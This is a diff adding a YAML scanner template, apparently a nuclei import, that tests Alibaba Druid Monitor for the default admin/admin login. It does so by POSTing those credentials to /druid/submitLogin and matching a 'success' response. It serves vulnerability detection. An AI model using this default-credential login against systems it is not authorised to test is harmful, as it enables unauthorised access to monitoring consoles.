@@ -1,0 +1,50 @@
+id: druid-default-login
+name: Alibaba Druid Monitor Default Login
+author: pikpikcu,j4vaovo
+severity: high
+description: Alibaba Druid Monitor default login information (admin/admin) was discovered.
+tags:
+- druid
+- alibaba
+- default-login
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-798
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /druid/submitLogin HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /druid/submitLogin HTTP/1.1
+
+    Host: {{Host}}
+
+
+    loginUsername={{username}}&loginPassword={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: regex
+    regex:
+    - (?-ms:^success$)
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "error")
